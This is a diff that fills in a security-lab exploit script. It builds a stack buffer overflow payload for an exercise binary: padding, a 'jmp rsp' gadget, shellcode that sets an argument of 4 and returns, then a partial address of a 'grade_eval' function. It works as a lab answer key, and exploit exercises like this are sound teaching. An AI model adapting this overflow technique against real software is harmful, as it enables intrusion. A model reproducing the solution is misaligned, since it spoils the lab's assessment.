@@ -1,10 +1,18 @@
-#!/usr/bin/env python3
-"""Task 2: build the payload for attack/dark-calc.
+import sys, struct
 
-TODO: replace the empty payload with the bytes required by the lab.
-"""
-import sys
+p64 = lambda x: struct.pack("<Q", x)
+p32 = lambda x: struct.pack("<I", x)
 
-payload = b""
+offset      = 0x18
+jmp_rsp     = 0x0000000000401e0b  
+grade_eval  = 0x0000000000401a87   
 
-sys.stdout.buffer.write(payload)
+sc = b"\x6a\x04\x5f\x48\x83\xc4\x08\xc3" 
+
+payload  = b"A" * offset
+payload += p64(jmp_rsp)          
+payload += sc                    
+payload += p64(grade_eval)[:-1]    
+
+assert b'\n' not in payload
+sys.stdout.buffer.write(payload + b'\n')
